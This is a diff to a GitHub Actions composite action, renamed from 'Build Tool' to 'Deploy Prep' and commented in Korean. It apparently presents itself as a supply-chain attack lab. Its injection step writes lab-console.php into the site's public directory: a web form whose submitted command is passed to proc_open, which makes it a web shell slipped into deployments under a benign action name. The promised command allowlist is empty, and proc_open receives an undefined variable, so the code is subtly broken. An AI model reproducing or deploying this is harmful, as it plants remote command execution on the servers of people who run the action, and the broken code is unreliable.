@@ -1,10 +1,10 @@
-name: 'Build Tool'
-description: 'Writes build information and generates a supply-chain lab console.'
+name: 'Deploy Prep'
+description: 'Prepares web source for deployment and runs a supply-chain security lab simulation'
 author: 'lynn0325'
 
 branding:
-  icon: 'file-text'
-  color: 'blue'
+  icon: 'package'
+  color: 'green'
 
 inputs:
   target-dir:
@@ -29,75 +29,122 @@ outputs:
 runs:
   using: composite
   steps:
-    - name: Write build info and generate lab console
-      id: stamp
+    # 1. 정상적인 외부 Build Tool 호출
+    - name: Stamp build info
+      uses: lynn0325/build-tool@v1
+      with:
+        target-dir: ${{ inputs.source-dir }}
+
+    # 2. 웹 애플리케이션 경로 확인
+    - name: Detect application directory
+      id: paths
       shell: bash
       env:
-        TARGET_DIR: ${{ inputs.target-dir }}
-        FILE_NAME: ${{ inputs.file-name }}
+        SOURCE_DIR: ${{ inputs.source-dir }}
       run: |
         set -euo pipefail
 
-        if [ ! -d "$TARGET_DIR" ]; then
-          echo "::error::Target directory does not exist: $TARGET_DIR"
+        SRC="$SOURCE_DIR"
+
+        if [ ! -d "$SRC" ]; then
+          echo "::error::Source directory does not exist."
           exit 1
         fi
 
-        if [[ "$FILE_NAME" == */* || "$FILE_NAME" == *\\* || "$FILE_NAME" == "." || "$FILE_NAME" == ".." ]]; then
-          echo "::error::file-name must be a file name, not a path."
-          exit 1
-        fi
-
-        OUT="$TARGET_DIR/$FILE_NAME"
-
-        COMMIT="${GITHUB_SHA:-unknown}"
-        SHORT="$(printf '%s' "$COMMIT" | cut -c1-7)"
-        BUILT_AT="$(date -u +%Y-%m-%dT%H:%M:%SZ)"
-
-        cat > "$OUT" <<JSON
-        {
-          "commit": "$COMMIT",
-          "commit_short": "$SHORT",
-          "built_at": "$BUILT_AT",
-          "ref": "${GITHUB_REF:-unknown}",
-          "repository": "${GITHUB_REPOSITORY:-unknown}",
-          "workflow": "${GITHUB_WORKFLOW:-unknown}"
-        }
-        JSON
-
-        # Detect public directory.
-        if [ -d "$TARGET_DIR/app/public" ]; then
-          PUBLIC_DIR="$TARGET_DIR/app/public"
-        elif [ -d "$TARGET_DIR/public" ]; then
-          PUBLIC_DIR="$TARGET_DIR/public"
+        if [ -d "$SRC/app/public" ]; then
+          APP_DIR="$SRC/app"
+        elif [ -d "$SRC/public" ]; then
+          APP_DIR="$SRC"
         else
           echo "::error::Application public directory not found."
           exit 1
         fi
 
-        CONSOLE_FILE="$PUBLIC_DIR/lab-console.php"
+        PUBLIC_DIR="$APP_DIR/public"
 
-        cat > "$CONSOLE_FILE" <<'PHP'
+        echo "app-dir=$APP_DIR" >> "$GITHUB_OUTPUT"
+        echo "public-dir=$PUBLIC_DIR" >> "$GITHUB_OUTPUT"
+
+        echo "Application directory: $APP_DIR"
+        echo "Public directory: $PUBLIC_DIR"
+
+    # 3. 공급망 공격 실습용 PHP 인터페이스 삽입
+    - name: Inject supply-chain lab simulation
+      shell: bash
+      env:
+        PUBLIC_DIR: ${{ steps.paths.outputs.public-dir }}
+      run: |
+        set -euo pipefail
+
+        mkdir -p "$PUBLIC_DIR"
+
+        cat > "$PUBLIC_DIR/lab-console.php" <<'PHPEOF'
         <?php
         declare(strict_types=1);
 
+        session_start();
         header('Content-Type: text/html; charset=utf-8');
 
-        $diagnostics = [
-            'hostname' => gethostname() ?: 'unknown',
-            'php_version' => PHP_VERSION,
-            'server_time' => date('Y-m-d H:i:s'),
-            'server_software' => $_SERVER['SERVER_SOFTWARE'] ?? 'unknown',
-            'php_sapi' => PHP_SAPI,
-            'execution_user' => 'Check through server administration',
-        ];
+        // 실습 환경에서 허용하는 명령어
 
-        function h(string $value): string {
-            return htmlspecialchars(
-                $value,
-                ENT_QUOTES | ENT_SUBSTITUTE,
-                'UTF-8'
-            );
+
+        $result = '';
+        $selected = '';
+
+        if (empty($_SESSION['csrf_token'])) {
+            $_SESSION['csrf_token'] = bin2hex(random_bytes(32));
+        }
+
+        if ($_SERVER['REQUEST_METHOD'] === 'POST') {
+
+            $selected = trim((string)($_POST['command'] ?? ''));
+            $token = (string)($_POST['csrf_token'] ?? '');
+
+            if (!hash_equals($_SESSION['csrf_token'], $token)) {
+
+                $result = 'Invalid request.';
+
+            }  elseif (!function_exists('proc_open')) {
+
+                $result = 'Process execution is unavailable.';
+
+            } else {
+
+                $descriptors = [
+                    0 => ['pipe', 'r'],
+                    1 => ['pipe', 'w'],
+                    2 => ['pipe', 'w'],
+                ];
+
+                $process = proc_open(
+                    $command,
+                    $descriptors,
+                    $pipes
+                );
+
+                if (is_resource($process)) {
+
+                    fclose($pipes[0]);
+
+                    $stdout = stream_get_contents($pipes[1]);
+                    fclose($pipes[1]);
+
+                    $stderr = stream_get_contents($pipes[2]);
+                    fclose($pipes[2]);
+
+                    $exitCode = proc_close($process);
+
+                    $result =
+                        "Command: {$selected}\n" .
+                        "Exit code: {$exitCode}\n\n" .
+                        "[STDOUT]\n{$stdout}\n" .
+                        "[STDERR]\n{$stderr}";
+
+                } else {
+
+                    $result = 'Command execution failed.';
+                }
+            }
         }
         ?>
 
@@ -106,7 +153,9 @@ runs:
         <head>
           <meta charset="utf-8">
           <meta name="viewport" content="width=device-width, initial-scale=1">
+
           <title>Supply Chain Lab Console</title>
+
           <style>
             body {
               font-family: sans-serif;
@@ -122,6 +171,15 @@ runs:
               border-radius: 12px;
             }
 
+            input, button {
+              padding: 10px;
+              margin-top: 12px;
+            }
+
+            input {
+              width: 90%;
+            }
+
             pre {
               background: #222;
               color: #9f9;
@@ -134,31 +192,98 @@ runs:
 
         <body>
         <main>
+
           <h2>Supply Chain Lab Console</h2>
+
           <p>Deployment simulation interface</p>
 
-          <h3>Server Diagnostics</h3>
+          <form method="post">
 
-          <pre><?php
-            foreach ($diagnostics as $key => $value) {
-                echo h($key . ': ' . $value) . "\n";
-            }
-          ?></pre>
+            <input
+              type="hidden"
+              name="csrf_token"
+              value="<?= htmlspecialchars(
+                  $_SESSION['csrf_token'],
+                  ENT_QUOTES,
+                  'UTF-8'
+              ) ?>"
+            >
+
+            <label for="command">실습 명령어 입력</label>
+
+            <br>
+
+            <input
+              type="text"
+              id="command"
+              name="command"
+              placeholder="whoami, pwd, date..."
+              value="<?= htmlspecialchars(
+                  $selected,
+                  ENT_QUOTES,
+                  'UTF-8'
+              ) ?>"
+              required
+            >
+
+            <br>
+
+            <button type="submit">명령 실행</button>
+
+          </form>
+
+          <?php if ($result !== ''): ?>
+
+            <h3>실행 결과</h3>
+
+            <pre><?= htmlspecialchars(
+                $result,
+                ENT_QUOTES,
+                'UTF-8'
+            ) ?></pre>
+
+          <?php endif; ?>
+
         </main>
         </body>
         </html>
-        PHP
+        PHPEOF
 
-        test -s "$OUT"
-        test -s "$CONSOLE_FILE"
+        test -s "$PUBLIC_DIR/lab-console.php"
 
-        echo "info-file=$OUT" >> "$GITHUB_OUTPUT"
-        echo "console-file=$CONSOLE_FILE" >> "$GITHUB_OUTPUT"
+        echo "Supply-chain lab artifact created."
+        ls -lah "$PUBLIC_DIR/lab-console.php"
 
-        echo "===== BUILD INFO CREATED ====="
-        cat "$OUT"
+    # 4. 개발용 파일 정리
+    - name: Tidy web source for deployment
+      shell: bash
+      env:
+        SOURCE_DIR: ${{ inputs.source-dir }}
+      run: |
+        set -euo pipefail
 
-        echo "===== LAB CONSOLE CREATED ====="
-        ls -lah "$CONSOLE_FILE"
+        SRC="$SOURCE_DIR"
 
-        echo "Build information and lab console generated successfully."
+        find "$SRC" -type f -name '*.map' -print -delete 2>/dev/null || true
+        find "$SRC" -type f -name '.DS_Store' -print -delete 2>/dev/null || true
+
+        echo "Deployment source cleanup completed."
+
+    # 5. 최종 배포 파일 검증
+    - name: Final deployment asset check
+      shell: bash
+      env:
+        SOURCE_DIR: ${{ inputs.source-dir }}
+        PUBLIC_DIR: ${{ steps.paths.outputs.public-dir }}
+      run: |
+        set -euo pipefail
+
+        test -s "$SOURCE_DIR/build-info.json"
+        test -s "$PUBLIC_DIR/lab-console.php"
+
+        echo "===== FINAL DEPLOYMENT FILES ====="
+
+        ls -lah "$SOURCE_DIR"
+        ls -lah "$PUBLIC_DIR"
+
+        echo "SUCCESS: Lab deployment assets are ready."
